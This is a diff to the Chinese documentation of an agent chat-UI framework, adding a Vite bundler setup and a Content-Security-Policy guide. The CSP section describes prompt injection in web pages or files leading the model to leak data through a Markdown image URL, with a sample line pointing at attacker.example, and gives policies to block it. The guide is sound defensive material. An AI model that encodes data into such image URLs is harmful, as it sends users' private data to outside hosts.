@@ -641,6 +641,56 @@ lovia.registerView('dashboard', {
 
 [`examples/33_web_extensions.py`](../../examples/33_web_extensions.py) 的文档视图就是这样画的。
 
+#### 配合打包工具
+
+`ChatUI(scripts=[...])` 的条目可以是 URL，所以开发时可以指向 Vite 开发服务器，生产时指向构建产物：
+
+```python
+def ui(dev_server: str | None) -> ChatUI:
+    if dev_server:  # Vite serves the source with HMR and injects the CSS
+        return ChatUI(assets="ui", scripts=[f"{dev_server}/src/dev.ts"])
+    return ChatUI(assets="ui", scripts=["dist/app.js"], styles=["dist/app.css"])
+```
+
+宿主页面是 lovia 的页面，而不是 Vite 的 `index.html`，因此 Vite 配置里要改三处，并多加一个文件：
+
+```ts
+// vite.config.ts
+export default defineConfig(({ command }) => ({
+  plugins: [react()],
+  // Library mode leaves process.env.NODE_ENV for a consumer to replace;
+  // here the browser is the consumer.
+  define:
+    command === 'build' ? { 'process.env.NODE_ENV': JSON.stringify('production') } : {},
+  // No index.html to crawl: name the entry, or the first request fails
+  // (504 Outdated Optimize Dep) while Vite re-bundles the dependencies.
+  optimizeDeps: { entries: ['src/dev.ts'] },
+  // Asset URLs must point back at Vite, not at the lovia page's origin.
+  server: { port: 5173, strictPort: true, origin: 'http://localhost:5173' },
+  build: {
+    outDir: '../ui/dist',
+    lib: { entry: 'src/main.tsx', formats: ['es'], fileName: () => 'app.js', cssFileName: 'app' },
+  },
+}));
+```
+
+```ts
+// src/dev.ts: the dev entry. Vite's index.html would install React
+// Refresh's preamble; here it must come before any component module.
+import '@vitejs/plugin-react/preamble';
+import './main';
+```
+
+- `vite build` 产出一个 ES 模块（外加它的 CSS），页面像导入其他脚本一样导入它；视图在
+  `src/main.tsx` 里注册。
+- 页面从另一个源（`localhost:5173`）导入开发入口。Vite 默认的 `server.cors` 允许 `localhost` 和
+  `127.0.0.1` 上的页面；lovia 页面放在其他主机上时，要把它加进去。
+- 加载超过 5 秒的脚本不再阻塞页面启动（见[扩展脚本](#扩展脚本)），所以开发时首次加载较慢，
+  视图会晚一些注册。
+
+[lovia-react](https://github.com/cymoo/lovia-react) 是完整的示例：用 Tailwind 和 shadcn/ui 写样式的
+React 视图，以及一个从 Vite 加载它们的 `--dev` 参数。
+
 ## UI 组件
 
 工具结果可以渲染成 UI（可排序的表格、指标卡片等），而不只是文本。工具返回
@@ -1232,8 +1282,55 @@ agent = Agent(name="coder", model="<model>", plugins=[Goal()],
   lovia 渲染的不可信内容（`html` 页面、文件面板的 HTML 预览）运行在自带防护的框架里：不透明源，
   也不能把自己导航到别处。你自己设置的页面策略（在反向代理或中间件里）会被这些 `srcdoc` 框架
   继承；页面依赖内联脚本，所以 `script-src` 必须允许内联；`frame-src` 不影响 `srcdoc` 框架。
+  下文给出一个起步用的策略。
 
 生产使用前请阅读完整的[生产部署](deployment.md)指南。
+
+### Content-Security-Policy 示例
+
+页面会渲染模型写的 Markdown，其中指向其他主机的图片在回复显示时就会被请求。如果模型读到了
+不该外传的内容（网页或文件里的提示注入可以要求它这么做），它可以把这些数据放进图片 URL：
+`![](https://attacker.example/?d=...)`，浏览器就会把它发出去。链接还需要用户点击，图片不需要。
+
+能挡住这一点的最小策略是限制图片的来源。把它放在 `head` block 里：
+
+```html+jinja
+{% block head %}
+<meta http-equiv="Content-Security-Policy" content="img-src 'self' data: blob:">
+{% endblock %}
+```
+
+`data:` 是必需的：图表导出和样式表里的图标都用到它。lovia 自己的代码目前不显示 `blob:` 图片；
+保留 `blob:` 是为了让扩展可以预览它手里的文件。`srcdoc` 框架会继承这条策略：`html` 页面本来就
+只允许 `data:` 和 `blob:` 图片；文件面板的 HTML 预览里的图片现在也要过这条规则，用户依赖这个
+预览的话请检查一下。
+
+更严格的策略（带 `default-src`，写在同一个标签里，或由反向代理以响应头下发）必须继续允许页面
+及其框架用到的东西：
+
+```text
+default-src 'self';
+script-src 'self' 'unsafe-inline';
+style-src 'self' 'unsafe-inline';
+img-src 'self' data: blob:;
+font-src 'self' data:;
+media-src 'self' data: blob:;
+connect-src 'self';
+object-src 'self'
+```
+
+- 脚本的 `'unsafe-inline'`：页面顶部的主题脚本、包住每个不可信文档的框架里的转发脚本，以及
+  `html` 页面自己的脚本。样式：这些框架里的 `<style>` 元素。
+- `connect-src 'self'`：API 请求和 `/api/events` 事件流。
+- `object-src 'self'`：PDF 预览是一个 `<embed>`。
+- `font-src data:` 和 `media-src data: blob:`：`html` 页面自己的策略允许这些；不写的话，这类
+  页面就用不了它们。
+- Mermaid 和 ECharts 在首次使用时从应用的 `/static/` 加载，`'self'` 已经覆盖。不需要
+  `'unsafe-eval'`。
+- 加上 `ChatUI(scripts=, styles=)` 和模板 block 加载资源的来源。
+- `frame-src` 不影响 `srcdoc` 框架；按你自己的 iframe 需要设置。
+
+加上策略后看一下浏览器控制台里的 CSP 报错：你的扩展或视图可能还需要更多。
 
 ## 延伸阅读
 
